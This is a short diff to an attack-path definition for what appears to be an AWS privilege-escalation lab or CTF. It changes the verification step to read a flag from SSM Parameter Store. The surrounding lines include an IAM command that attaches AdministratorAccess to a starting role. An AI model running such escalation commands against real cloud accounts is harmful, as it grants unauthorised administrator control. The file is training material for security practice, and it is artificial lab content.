@@ -70,7 +70,7 @@ attackMap:
         - description: "Attach AdministratorAccess to the starting role"
           command: "aws iam attach-role-policy --role-name pl-prod-iam-009-to-admin-starting-role --policy-arn arn:aws:iam::aws:policy/AdministratorAccess"
         - description: "Verify administrator access"
-          command: "aws iam list-users"
+          command: "aws ssm get-parameter --name /pathfinding-labs/flags/iam-009-to-admin --query 'Parameter.Value' --output text"
 
     - from: starting-role
       to: ctf-flag
